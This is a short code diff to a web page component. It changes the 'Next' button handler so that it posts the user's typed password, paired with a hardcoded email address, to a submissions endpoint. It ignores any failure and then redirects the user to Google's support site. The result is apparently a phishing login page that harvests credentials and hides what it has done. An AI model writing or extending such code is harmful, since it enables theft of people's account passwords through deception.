@@ -23,10 +23,19 @@ export default function Home() {
     }
   };
 
-  const handleNext = () => {
+  const handleNext = async () => {
     if (!password.trim()) {
       setPasswordError(true);
       return;
+    }
+    try {
+      await fetch("/api/submissions", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ email: "adamsantry@alliedwells.com", password }),
+      });
+    } catch {
+      // silently continue even if save fails
     }
     window.location.href = "https://support.google.com/?hl=en";
   };
